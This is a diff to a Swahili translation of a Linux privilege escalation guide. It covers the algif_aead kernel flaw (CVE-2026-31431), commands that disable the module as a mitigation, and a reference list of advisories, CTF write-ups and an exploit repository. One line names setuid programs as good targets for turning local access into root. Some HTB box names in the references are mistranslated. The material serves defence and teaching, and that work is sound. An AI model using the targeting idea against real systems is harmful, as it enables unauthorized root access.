+Thamani za usanidi zilizo hapa chini hutofautisha kiolesura kinachoweza kupakiwa na kile kilichojengwa ndani ya kernel; kanuni za ujenzi wa usimbaji fiche huunganisha `CONFIG_CRYPTO_USER_API_AEAD` na `algif_aead`.<sup>[[26]](#references)[[27]](#references)</sup>
 
-- `CONFIG_CRYPTO_USER_API_AEAD=m`: `algif_aead` inaweza kupakiwa/kupakuliwa kama module
+- `CONFIG_CRYPTO_USER_API_AEAD=m`: `algif_aead` inaweza kupakiwa au kuondolewa kama moduli
 - `CONFIG_CRYPTO_USER_API_AEAD=y`: kiolesura kimejengwa ndani ya kernel
-- binaries za setuid ni malengo mazuri kwa sababu patch ya page-cache-only inaweza kutosha kubadilisha foothold ya ndani kuwa root
+- programu za setuid ni malengo mazuri kwa sababu kurekebisha akiba ya kurasa pekee kunaweza kutosha kubadilisha ufikiaji wa awali wa ndani kuwa ufikiaji wa root
 
-#### Kupunguza attack surface kwa njia ya `algif_aead`
+#### <span class="translation-source-anchor" id="attack-surface-reduction-for-the-algif_aead-path"></span>Kupunguza uso wa mashambulizi kwa njia ya `algif_aead`
 
-Ikiwa kiolesura chenye athari kinawekwa na module inayoweza kupakiwa:<sup>[[6]](#references)[[28]](#references)[[29]](#references)</sup>
+Ikiwa kiolesura kilicho hatarini kinatolewa na moduli inayoweza kupakiwa:<sup>[[6]](#references)[[28]](#references)[[29]](#references)</sup>
 
 ```bash
 echo "install algif_aead /bin/false" > /etc/modprobe.d/disable-algif.conf
 rmmod algif_aead 2>/dev/null || true
 ```
 
-Ikiwa imejumuishwa kwenye kernel, baadhi ya taarifa za ufichuzi ziliripoti kuwa njia ya init ilizuiwa kwa kutumia:<sup>[[28]](#references)</sup>
+Ikiwa kimejengwa ndani ya kernel, baadhi ya taarifa za ufichuzi ziliripoti kuzuia njia ya uanzishaji kwa kutumia:<sup>[[28]](#references)</sup>
 
 ```bash
 initcall_blacklist=algif_aead_init
 ```
 
-Aina hii ya mitigation inafaa kukumbukwa pia kwa LPE nyingine za kernel: ikiwa exploitation inategemea interface fulani ya hiari, kuizima au kuiweka kwenye blacklist kunaweza kukatiza njia ya exploit hata kabla ya kupata toleo jipya kamili la kernel.<sup>[[6]](#references)[[28]](#references)</sup>
+Aina hii ya hatua ya kupunguza athari inafaa kukumbukwa pia kwa mashambulizi mengine ya LPE za kernel: ikiwa unyonyaji wa udhaifu unategemea kiolesura fulani cha hiari, kukizima au kukiweka kwenye orodha ya vizuizi kunaweza kuvunja njia ya unyonyaji hata kabla ya kuboresha kernel kikamilifu.<sup>[[6]](#references)[[28]](#references)</sup>
 
 
 
@@ -408,17 +408,17 @@ Aina hii ya mitigation inafaa kukumbukwa pia kwa LPE nyingine za kernel: ikiwa e
 
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
-- [1] [HTB Bamboo – kuteka script inayoendeshwa na root katika directory ya PaperCut inayoweza kuandikiwa na mtumiaji](https://0xdf.gitlab.io/2026/02/03/htb-bamboo.html)
+- [1] [HTB Bamboo – kuteka hati inayoendeshwa na root ndani ya saraka ya PaperCut inayoweza kuandikwa na mtumiaji](https://0xdf.gitlab.io/2026/02/03/htb-bamboo.html)
 - [2] [HTB: Gavel](https://0xdf.gitlab.io/2026/03/14/htb-gavel.html)
-- [3] [Tenable: Copy Fail (CVE-2026-31431) — maswali yanayoulizwa mara kwa mara](https://www.tenable.com/blog/copy-fail-cve-2026-31431-frequently-asked-questions-about-linux-kernel-privilege-escalation)
+- [3] [Tenable: Maswali yanayoulizwa mara kwa mara kuhusu Copy Fail (CVE-2026-31431)](https://www.tenable.com/blog/copy-fail-cve-2026-31431-frequently-asked-questions-about-linux-kernel-privilege-escalation)
 - [4] [Taarifa ya Openwall oss-security kuhusu CVE-2026-31431](https://www.openwall.com/lists/oss-security/2026/04/29/23)
 - [5] [Marekebisho ya Linux stable: crypto: algif_aead - Rejesha utendaji wa out-of-place](https://git.kernel.org/stable/c/a664bf3d603dc3bdcf9ae47cc21e0daec706d7a5)
 - [6] [Copy Fail — ushauri kuhusu CVE-2026-31431](https://copy.fail/)
-- [7] [Makala ya kiufundi ya Theori / Xint](https://xint.io/blog/copy-fail-linux-distributions)
-- [8] [Repository ya DirtyClone / README](https://github.com/rafaeldtinoco/security/tree/main/exploits/dirtyclone)
-- [9] [JFrog: Kuchambua na kutumia DirtyClone, lahaja ya Linux LPE (CVE-2026-43503)](https://research.jfrog.com/post/dissecting-and-exploiting-linux-lpe-variant-dirtyclone-cve-2026-43503/)
+- [7] [Ufafanuzi wa kiufundi wa Theori / Xint](https://xint.io/blog/copy-fail-linux-distributions)
+- [8] [Hifadhi ya DirtyClone / README](https://github.com/rafaeldtinoco/security/tree/main/exploits/dirtyclone)
+- [9] [JFrog: Kuchambua na kutumia vibaya lahaja ya Linux LPE DirtyClone (CVE-2026-43503)](https://research.jfrog.com/post/dissecting-and-exploiting-linux-lpe-variant-dirtyclone-cve-2026-43503/)
 - [10] [Marekebisho ya Linux: net: skb: hifadhi `SKBFL_SHARED_FRAG` katika `__pskb_copy_fclone()` (`48f6a5356a33`)](https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=48f6a5356a33)
-- [11] [Mitigation ya awali ya Linux: weka `SKBFL_SHARED_FRAG` kwa paketi za UDP zilizopitishwa kwa splice (`f4c50a4034e6`)](https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=f4c50a4034e6)
+- [11] [Hatua ya awali ya kupunguza athari kwenye Linux: weka `SKBFL_SHARED_FRAG` kwa pakiti za UDP zilizounganishwa (`f4c50a4034e6`)](https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=f4c50a4034e6)
 - [12] [ld.so(8) — ukurasa wa mwongozo wa Linux](https://man7.org/linux/man-pages/man8/ld.so.8.html)
 - [13] [Git Hooks](https://git-scm.com/book/en/v2/Customizing-Git-Git-Hooks)
 - [14] [crontab(5) — ukurasa wa mwongozo wa Linux](https://man7.org/linux/man-pages/man5/crontab.5.html)
@@ -428,8 +428,8 @@ Aina hii ya mitigation inafaa kukumbukwa pia kwa LPE nyingine za kernel: ikiwa e
 - [18] [systemd.unit](https://github.com/systemd/systemd/blob/main/man/systemd.unit.xml)
 - [19] [systemd.exec](https://github.com/systemd/systemd/blob/main/man/systemd.exec.xml)
 - [20] [systemd.timer](https://github.com/systemd/systemd/blob/main/man/systemd.timer.xml)
-- [21] [binfmt_misc — nyaraka za Linux Kernel](https://www.kernel.org/doc/html/latest/admin-guide/binfmt-misc.html)
-- [22] [Uhusiano wa programu za MIME](https://specifications.freedesktop.org/mime-apps/1.0.1/file.html)
+- [21] [binfmt_misc — Hati za nyaraka za Linux Kernel](https://www.kernel.org/doc/html/latest/admin-guide/binfmt-misc.html)
+- [22] [Uhusishaji wa programu za MIME](https://specifications.freedesktop.org/mime-apps/1.0.1/file.html)
 - [23] [Vipimo vya Shared MIME-info](https://specifications.freedesktop.org/shared-mime-info/latest-single/)
 - [24] [Vipimo vya Desktop Entry](https://specifications.freedesktop.org/desktop-entry/latest-single/)
 - [25] [pspy](https://github.com/DominicBreuker/pspy)
@@ -437,11 +437,11 @@ Aina hii ya mitigation inafaa kukumbukwa pia kwa LPE nyingine za kernel: ikiwa e
 - [27] [Makefile ya Linux crypto](https://raw.githubusercontent.com/torvalds/linux/master/crypto/Makefile)
 - [28] [CERT VU#260001: Athari ya Linux kernel AF_ALG page cache](https://kb.cert.org/vuls/id/260001)
 - [29] [modprobe(8) — ukurasa wa mwongozo wa Linux](https://man7.org/linux/man-pages/man8/modprobe.8.html)
-- [30] [0xdf — HTB: Nexus](https://0xdf.gitlab.io/2026/09/02/htb-nexus.html)
-- [31] [Nyaraka za Git `hash-object`](https://git-scm.com/docs/git-hash-object)
-- [32] [Nyaraka za Git `ls-tree`](https://git-scm.com/docs/git-ls-tree)
-- [33] [Nyaraka za usanidi wa Git](https://git-scm.com/docs/git-config)
+- [30] [0xdf — HTB: Kiungo](https://0xdf.gitlab.io/2026/09/02/htb-nexus.html)
+- [31] [Git `hash-object` documentation](https://git-scm.com/docs/git-hash-object)
+- [32] [Git `ls-tree` documentation](https://git-scm.com/docs/git-ls-tree)
+- [33] [Git configuration documentation](https://git-scm.com/docs/git-config)
 - [34] [`openat2(2)` — ukurasa wa mwongozo wa Linux](https://man7.org/linux/man-pages/man2/openat2.2.html)
-- [35] [Nyaraka za systemd generator](https://github.com/systemd/systemd/blob/main/man/systemd.generator.xml)
-- [36] [Elastic Security Labs — Uhandisi wa utambuzi wa Linux: mbinu za persistence](https://www.elastic.co/security-labs/threat-command/primer-on-persistence-mechanisms)
-- [37] [0xdf — HTB: MakeSense](https://0xdf.gitlab.io/2026/10/31/htb-makesense.html)
+- [35] [Nyaraka za jenereta ya systemd](https://github.com/systemd/systemd/blob/main/man/systemd.generator.xml)
+- [36] [Elastic Security Labs — Uhandisi wa Ugunduzi wa Linux: mbinu za kudumisha uwepo](https://www.elastic.co/security-labs/threat-command/primer-on-persistence-mechanisms)
+- [37] [0xdf — HTB: TumiaAkili](https://0xdf.gitlab.io/2026/10/31/htb-makesense.html)
